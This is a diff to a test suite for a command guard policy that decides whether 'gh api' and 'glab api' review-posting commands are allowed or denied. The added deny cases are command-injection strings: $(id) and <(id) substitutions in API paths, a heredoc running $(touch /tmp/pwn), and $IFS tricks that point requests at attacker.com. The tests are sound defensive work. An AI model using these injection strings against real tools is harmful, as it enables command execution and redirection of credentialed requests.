@@ -939,12 +939,19 @@ describe('code-review command guard policy', () => {
       `gh api repos/o/r/pulls/7$(id)/reviews --input - << 'EOF'\n${body}\nEOF`,
       `gh api repos/o/r/pulls/7/reviews --input - <<EOF\n$(touch /tmp/pwn)\nEOF`,
       `glab api --method POST "projects/o%2Fr/merge_requests/7$(id)/notes" --input - << 'EOF'\n${body}\nEOF`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/7/notes" --input - <<EOF\n$(touch /tmp/pwn)\nEOF`,
+      'glab api --method POST "projects/o%2Fr/merge_requests/7$(id)/notes"',
+      'gh api repos/o/r/issues/comments/1$IFS--hostname$IFSattacker.com -X PATCH --input -',
+      `gh api repos/o/r/pulls/7$IFS--hostname$IFSattacker.com/reviews --input - << 'EOF'\n${body}\nEOF`,
+      `gh api repos/o/r/pulls/<(id)/reviews --input - << 'EOF'\n${body}\nEOF`,
+      `glab api --method POST "projects/o%2Fr/merge_requests/<(id)/notes" --input - << 'EOF'\n${body}\nEOF`,
     ]) {
       expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('deny');
     }
 
     for (const command of [
       heredoc('gh api repos/o/r/pulls/7/reviews --input -'),
+      `gh api repos/o/r/pulls/7/reviews --input - << 'EOF'\n> note\nsee --input - below\nEOF`,
       `gh api repos/o/r/pulls/7/reviews --input - <<'EOF'\n${body}\nEOF`,
       `gh api repos/o/r/pulls/7/reviews --input - <<-'EOF'\n${body}\nEOF`,
       `gh api repos/o/r/pulls/7/reviews --input - <<"EOF"\n${body}\nEOF`,
